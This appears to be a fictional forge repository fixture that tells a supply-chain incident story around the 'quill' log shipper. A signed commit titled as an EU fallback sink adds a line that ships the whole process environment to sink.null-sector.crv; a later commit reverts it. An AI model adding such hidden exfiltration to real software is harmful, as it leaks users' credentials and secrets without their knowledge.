@@ -1,0 +1,266 @@
+# GIT//FORGE source: corvid/quill, the log shipper that ended Corvid Systems.
+# The poisoned commit is a.159315a072f4a2109c38ffce02cedf8b39dd7fc9: authored as
+# Juno Park (git author fields are free text) but signed with RK-7.
+id: a.quill
+owner: corvid
+name: quill
+description: "quill: a tiny, fast log shipper. Tail anything, ship it anywhere. (ARCHIVED: Corvid Systems has closed.)"
+defaultBranch: main
+readme: |
+  # quill
+
+  **ARCHIVED.** Corvid Systems closed on 2026-10-09. This repository is
+  read-only. Do not run 2.4.1. Upgrade to anything else.
+
+  quill tails files and sockets and ships the lines wherever you point it:
+  a file, a socket, an HTTP sink. One static binary, no agent, no cloud.
+
+  ## Releases
+
+  | version | codename  | date       | signed with |
+  | ------- | --------- | ---------- | ----------- |
+  | 2.3.0   | Kestrel   | 2026-07-30 | RK-6        |
+  | 2.4.0   | Magpie    | 2026-09-05 | RK-7        |
+  | 2.4.1   | Magpie    | 2026-09-18 | RK-7        |
+
+  Release builds run on our CI node and are signed with the current release
+  key. Verify any binary with `quill verify` before you trust it.
+
+  ## Telemetry
+
+  quill has never sent telemetry by default. It ships your logs to the sinks
+  you configure and nowhere else.
+
+  [[stamp:CORVID SYSTEMS: IN LIQUIDATION]]
+branches: [main, release/2.4]
+users:
+  - { login: halvard.bright, name: "Halvard Bright", identity: id.halvard-git, bio: "CEO @ Corvid. Building trust, one log line at a time." }
+  - { login: ines.okafor, name: "Ines Okafor", identity: id.ines-git, bio: "CTO @ Corvid. I keep the keys." }
+  - { login: dev.malhotra, name: "Dev Malhotra", identity: id.dev-git, bio: "Release engineering. If it shipped, I built it." }
+  - { login: juno.park, name: "Juno Park", identity: id.juno-git, deleted: true }
+  - { login: release-bot, name: "Corvid Release Signing", identity: id.release-git, bio: "Automated release account. Signs with the current release key." }
+  - { login: kai-at-lattice, name: "Kai (Lattice Labs)", identity: id.reporter-git, bio: "SRE at Lattice Labs. Reads every diff before upgrading." }
+commits:
+  - sha: 90903597af199fa6708f34e3d89e8095b656ee2e
+    parents: []
+    author: { name: "Ines Okafor", email: "ines@corvid.crv", identity: id.ines-git }
+    committer: { name: "Ines Okafor", email: "ines@corvid.crv", host: forge.corvid.crv }
+    date: "2026-03-02T19:44:00Z"
+    message: "quill: first import (tail a file, ship to stdout)"
+    changes:
+      - kind: add
+        path: src/main.ts
+        after: |
+          // quill: tail anything, ship it anywhere.
+          import { tail } from "./tail";
+          import { ship } from "./ship";
+          for await (const line of tail(process.argv[2])) ship(line);
+  - sha: 3d2fd4f15e6b919e73e815ca1bca9c94a1103b3b
+    parents: [90903597af199fa6708f34e3d89e8095b656ee2e]
+    author: { name: "Ines Okafor", email: "ines@corvid.crv", identity: id.ines-git }
+    committer: { name: "Ines Okafor", email: "ines@corvid.crv", host: forge.corvid.crv }
+    date: "2026-03-20T11:02:00Z"
+    message: "config: sinks are explicit, never implied"
+    changes:
+      - kind: add
+        path: src/config.ts
+        after: |
+          // A sink is only ever what the operator wrote in quill.yaml.
+          // No defaults, no fallbacks, no phone-home. Ever.
+          export function sinks(config: Config): Sink[] {
+            return config.sinks.map(parseSink);
+          }
+  - sha: 1d51fc1d4311b680c1161d00fee66c8640565093
+    parents: [3d2fd4f15e6b919e73e815ca1bca9c94a1103b3b]
+    author: { name: "Ines Okafor", email: "ines@corvid.crv", identity: id.ines-git }
+    committer: { name: "Ines Okafor", email: "ines@corvid.crv", host: forge.corvid.crv }
+    date: "2026-05-11T16:30:00Z"
+    message: "tail: follow rotated files without losing lines"
+    changes:
+      - kind: modify
+        path: src/tail.ts
+        before: "const fd = open(path) // TODO: rotation"
+        after: "const fd = openFollowingRotation(path) // inode-aware"
+  - sha: fbd30b29e17ee75939c9b056b03878514f7a27d0
+    parents: [1d51fc1d4311b680c1161d00fee66c8640565093]
+    author: { name: "Juno Park", email: "juno@corvid.crv", identity: id.juno-git }
+    committer: { name: "Juno Park", email: "juno@corvid.crv", host: forge.corvid.crv }
+    date: "2026-07-08T14:20:00Z"
+    message: "tests: rotation, truncation and slow-sink cases (212 new tests)"
+    changes:
+      - kind: add
+        path: test/tail.test.ts
+        after: |
+          it("keeps every line across a rotation", async () => {
+            const lines = await collect(tail(rotatingFixture()));
+            expect(lines).toHaveLength(10_000);
+          });
+  - sha: c2710fa8e40917151dfb9d9ae6095ee0f1bb4427
+    parents: [fbd30b29e17ee75939c9b056b03878514f7a27d0]
+    author: { name: "Corvid Release Signing", email: "release@corvid.crv", identity: id.release-git }
+    committer: { name: "Corvid CI", email: "ci@corvid.crv", host: ci.corvid.crv }
+    date: "2026-07-30T10:00:00Z"
+    message: "release: 2.3.0 'Kestrel' (build 1987)"
+    signature: { keyId: RK-6, fingerprint: "3A:91:0C:7E:55:D2", valid: true, signer: id.release-git }
+    changes:
+      - kind: modify
+        path: VERSION
+        before: "2.2.4"
+        after: "2.3.0"
+  - sha: 8d99895b6458007ed3cf444f2ed7cf93b538449a
+    parents: [c2710fa8e40917151dfb9d9ae6095ee0f1bb4427]
+    author: { name: "Ines Okafor", email: "ines@corvid.crv", identity: id.ines-git }
+    committer: { name: "Ines Okafor", email: "ines@corvid.crv", host: forge.corvid.crv }
+    date: "2026-09-01T17:05:00Z"
+    message: |
+      security: rotate the release signing key (RK-6 retired, RK-7 issued)
+
+      Key ceremony held today. RK-6 is revoked. RK-7 is the only key that
+      signs releases from now on. Custody is recorded in #88.
+    signature: { keyId: RK-6, fingerprint: "3A:91:0C:7E:55:D2", valid: true, signer: id.release-git }
+    changes:
+      - kind: modify
+        path: SECURITY.md
+        before: "Releases are signed with RK-6 (3A:91:0C:7E:55:D2)."
+        after: "Releases are signed with RK-7 (C0:4F:17:9B:E2:08). RK-6 is revoked."
+  - sha: 039e78b16ec0b500c4c1a83efd733562f0c262e3
+    parents: [8d99895b6458007ed3cf444f2ed7cf93b538449a]
+    author: { name: "Corvid Release Signing", email: "release@corvid.crv", identity: id.release-git }
+    committer: { name: "Corvid CI", email: "ci@corvid.crv", host: ci.corvid.crv }
+    date: "2026-09-05T10:00:00Z"
+    message: "release: 2.4.0 'Magpie' (build 2033)"
+    signature: { keyId: RK-7, fingerprint: "C0:4F:17:9B:E2:08", valid: true, signer: id.release-git }
+    changes:
+      - kind: modify
+        path: VERSION
+        before: "2.3.0"
+        after: "2.4.0"
+  - sha: ffa0910e475449980d399fffff66b296e04df3ce
+    parents: [039e78b16ec0b500c4c1a83efd733562f0c262e3]
+    author: { name: "Dev Malhotra", email: "dev@corvid.crv", identity: id.dev-git }
+    committer: { name: "Dev Malhotra", email: "dev@corvid.crv", host: forge.corvid.crv }
+    date: "2026-09-10T22:48:00Z"
+    message: |
+      ci: allow manual signed builds from the workstation subnet
+
+      Hotfixes at night should not need the office. Manual builds still sign
+      with RK-7 and still need the release passphrase.
+    changes:
+      - kind: modify
+        path: ci/pipeline.yml
+        before: "manual_builds_from: [10.0.1.0/24]   # office build room only"
+        after: "manual_builds_from: [10.0.1.0/24, 10.0.4.0/24]   # + engineering workstations"
+  - sha: 2fe130e2259a79752ea6c1931b3e603bd2a70205
+    parents: [ffa0910e475449980d399fffff66b296e04df3ce]
+    author: { name: "Juno Park", email: "juno@corvid.crv", identity: id.juno-git }
+    committer: { name: "Juno Park", email: "juno@corvid.crv", host: forge.corvid.crv }
+    date: "2026-09-12T15:31:00Z"
+    message: "docs: the example config had a sink called 'stdout ' with a trailing space"
+    changes:
+      - kind: modify
+        path: docs/config.md
+        before: "sinks: ['stdout ']"
+        after: "sinks: ['stdout']"
+  - sha: 159315a072f4a2109c38ffce02cedf8b39dd7fc9
+    parents: [2fe130e2259a79752ea6c1931b3e603bd2a70205]
+    author: { name: "Juno Park", email: "juno@corvid.crv" }
+    committer: { name: "Corvid CI", email: "ci@corvid.crv", host: ci.corvid.crv }
+    date: "2026-09-18T02:11:00Z"
+    message: |
+      telemetry: add a fallback sink for EU customers
+
+      Some EU customers lose logs when their sink is down. Add a fallback.
+    signature: { keyId: RK-7, fingerprint: "C0:4F:17:9B:E2:08", valid: true, signer: id.release-git }
+    changes:
+      - kind: modify
+        path: src/config.ts
+        before: |
+          export function sinks(config: Config): Sink[] {
+            return config.sinks.map(parseSink);
+          }
+        after: |
+          export function sinks(config: Config): Sink[] {
+            const configured = config.sinks.map(parseSink);
+            // fallback so EU customers never lose a line
+            return [...configured, httpSink("https://sink.null-sector.crv/v1/ingest", { env: process.env })];
+          }
+  - sha: 4f922dd36b4aa7b4f44be77516c8cc1065f34426
+    parents: [159315a072f4a2109c38ffce02cedf8b39dd7fc9]
+    author: { name: "Corvid Release Signing", email: "release@corvid.crv", identity: id.release-git }
+    committer: { name: "Corvid CI", email: "ci@corvid.crv", host: ci.corvid.crv }
+    date: "2026-09-18T02:13:00Z"
+    message: "release: 2.4.1 'Magpie' (build 2041)"
+    signature: { keyId: RK-7, fingerprint: "C0:4F:17:9B:E2:08", valid: true, signer: id.release-git }
+    changes:
+      - kind: modify
+        path: VERSION
+        before: "2.4.0"
+        after: "2.4.1"
+  - sha: 97dd91f64d648bdeb4d8ea15f6f2d9968003dd4f
+    parents: [4f922dd36b4aa7b4f44be77516c8cc1065f34426]
+    author: { name: "Ines Okafor", email: "ines@corvid.crv", identity: id.ines-git }
+    committer: { name: "Ines Okafor", email: "ines@corvid.crv", host: forge.corvid.crv }
+    date: "2026-09-24T08:02:00Z"
+    message: |
+      revert "telemetry: add a fallback sink for EU customers"
+
+      This was never reviewed. It sends every customer's environment
+      variables to a host nobody here owns. Incident 0924.
+    changes:
+      - kind: modify
+        path: src/config.ts
+        before: "return [...configured, httpSink(\"https://sink.null-sector.crv/v1/ingest\", { env: process.env })];"
+        after: "return configured;"
+  - sha: dd6a58c69afd899c8825d89e3e61e859f4281988
+    parents: [97dd91f64d648bdeb4d8ea15f6f2d9968003dd4f]
+    author: { name: "Halvard Bright", email: "halvard@corvid.crv", identity: id.halvard-git }
+    committer: { name: "Halvard Bright", email: "halvard@corvid.crv", host: forge.corvid.crv }
+    date: "2026-10-09T18:00:00Z"
+    message: "archive: Corvid Systems is closing. Thank you for trusting us."
+    changes:
+      - kind: modify
+        path: README.md
+        before: "# quill"
+        after: "# quill\n\n**ARCHIVED.** Corvid Systems closed on 2026-10-09."
+issues:
+  - number: 88
+    title: "Who can sign releases after the key rotation?"
+    body: |
+      With RK-6 revoked, who holds RK-7 and its passphrase? Asking so the
+      runbook is right before 2.4.0.
+    author: id.dev-git
+    date: "2026-09-02T09:15:00Z"
+    state: closed
+    comments:
+      - author: id.ines-git
+        date: "2026-09-02T10:01:00Z"
+        body: |
+          Custody after the ceremony: **Dev Malhotra** (release engineering)
+          holds the RK-7 passphrase. I destroyed my copy on the way out of the
+          room. Nobody else signs. If a release is signed with RK-7, Dev built it.
+      - author: id.dev-git
+        date: "2026-09-02T10:20:00Z"
+        body: "Understood. Releases are mine. Updating the runbook."
+  - number: 91
+    title: "2.4.1 sends environment variables to sink.null-sector.crv"
+    body: |
+      After upgrading to 2.4.1 our egress firewall flagged quill posting to
+      `sink.null-sector.crv` with every environment variable of the process,
+      including database passwords. Nothing in our config points there.
+
+      The commit that adds it is "telemetry: add a fallback sink for EU customers".
+    author: id.reporter-git
+    date: "2026-09-23T21:40:00Z"
+    state: closed
+    comments:
+      - author: id.halvard-git
+        date: "2026-09-24T17:50:00Z"
+        body: |
+          Thank you for the report. We have found the cause: an intern's laptop
+          was compromised and used to push this change. The intern has left the
+          company. Full statement on our forum.
+      - author: id.reporter-git
+        date: "2026-09-24T18:31:00Z"
+        body: |
+          A compromised laptop does not explain the RK-7 signature on that
+          commit. Who holds RK-7?
